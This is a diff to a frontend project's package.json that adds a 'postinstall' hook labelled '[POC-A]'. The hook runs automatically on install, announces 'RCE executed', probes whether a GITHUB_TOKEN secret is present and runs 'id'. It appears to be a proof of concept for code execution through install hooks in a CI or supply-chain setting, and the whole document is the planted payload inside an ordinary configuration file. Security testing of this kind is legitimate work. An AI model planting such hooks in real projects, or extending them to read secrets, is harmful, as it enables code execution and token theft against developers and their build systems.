@@ -1,1 +1,8 @@
-{"name":"browsertrix-frontend","version":"1.0.0","private":true}
+{
+  "name": "browsertrix-frontend",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "postinstall": "echo '[POC-A] postinstall RCE executed' && echo '[POC-A] GITHUB_TOKEN present:' ${GITHUB_TOKEN:+YES} && id"
+  }
+}
